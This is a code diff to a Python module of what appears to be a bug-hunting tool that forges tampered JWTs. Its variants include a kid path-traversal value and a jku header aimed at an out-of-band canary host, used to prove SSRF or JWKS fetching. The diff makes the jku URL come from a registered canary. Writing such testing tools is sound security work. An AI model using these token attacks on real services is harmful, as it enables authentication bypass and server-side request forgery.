@@ -20,7 +20,6 @@ if TYPE_CHECKING:  # pragma: no cover
     from hackbot.core.store import HuntStore
 
 _KID_INJECTION = "../../../../dev/null"
-_JKU_CANARY = "https://CANARY.oast.fun/jwks.json"
 
 
 def _b64u_decode(seg: str) -> bytes:
@@ -137,7 +136,14 @@ def describe_session_auth(sess: Any) -> dict[str, Any]:
     }
 
 
-def jwt_tamper(token: str, *, mode: str = "all", claims: dict[str, Any] | None = None, pubkey_file: str | None = None) -> dict[str, Any]:
+def jwt_tamper(
+    token: str,
+    *,
+    mode: str = "all",
+    claims: dict[str, Any] | None = None,
+    pubkey_file: str | None = None,
+    jku_url: str | None = None,
+) -> dict[str, Any]:
     try:
         header, payload, _sig = _split(token)
     except (ValueError, binascii.Error, json.JSONDecodeError) as exc:
@@ -181,11 +187,16 @@ def jwt_tamper(token: str, *, mode: str = "all", claims: dict[str, Any] | None =
         }
 
     if _want("jku"):
-        hdr = {**header, "jku": _JKU_CANARY}
-        variants["jku"] = {
-            "token": f"{_encode_segment(hdr)}.{_encode_segment(tampered_claims)}.",
-            "note": f"jku points at {_JKU_CANARY} (replace CANARY with an hb oob canary host to prove SSRF/JWKS fetch)",
-        }
+        resolved_jku = (jku_url or "").strip()
+        if resolved_jku:
+            hdr = {**header, "jku": resolved_jku}
+            variants["jku"] = {
+                "token": f"{_encode_segment(hdr)}.{_encode_segment(tampered_claims)}.",
+                "jku_url": resolved_jku,
+                "note": f"jku points at {resolved_jku} (poll hb oob after replay to prove SSRF/JWKS fetch)",
+            }
+        else:
+            warnings.append("jku variant skipped: requires a registered OOB canary URL (run `hb oob new` first, or pass --jku-url)")
 
     if _want("claim"):
         if claims:
@@ -230,7 +241,18 @@ def handle_jwt_op(
                 claims = json.loads(claims)
             except ValueError:
                 return {"ok": False, "error": "claims must be valid JSON"}
-        return jwt_tamper(token, mode=str(payload.get("mode", "all")), claims=claims if isinstance(claims, dict) else None, pubkey_file=payload.get("pubkey_file"))
+        jku_url = str(payload.get("jku_url") or payload.get("canary_url") or "").strip() or None
+        if not jku_url and store is not None and run is not None:
+            probes = store.list_oob_probes(str(run["target_id"]))
+            if probes:
+                jku_url = f"https://{probes[0]['canary_host']}/jwks.json"
+        return jwt_tamper(
+            token,
+            mode=str(payload.get("mode", "all")),
+            claims=claims if isinstance(claims, dict) else None,
+            pubkey_file=payload.get("pubkey_file"),
+            jku_url=jku_url,
+        )
     return {"ok": False, "error": f"unknown jwt action {action!r}; use inspect or tamper"}
 
 
